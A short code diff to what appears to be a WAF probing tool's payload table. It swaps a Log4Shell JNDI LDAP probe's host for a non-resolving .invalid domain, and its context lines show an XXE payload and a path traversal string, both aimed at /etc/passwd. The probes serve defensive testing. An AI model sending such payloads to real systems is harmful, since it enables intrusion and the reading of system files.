@@ -38,7 +38,7 @@ _PROBE_SETS: Dict[str, List[str]] = {
         "?q=<!DOCTYPE+foo+[<!ENTITY+xxe+SYSTEM+'file:///etc/passwd'>]>",
     ],
     "log4shell": [
-        "?q=${jndi:ldap://oast.example.com/a}",
+        "?q=${jndi:ldap://ws-wafprobe.invalid/a}",   # yalnız engel yoklaması; .invalid hiç çözülmez
     ],
     "path_traversal": [
         "/../../../etc/passwd",
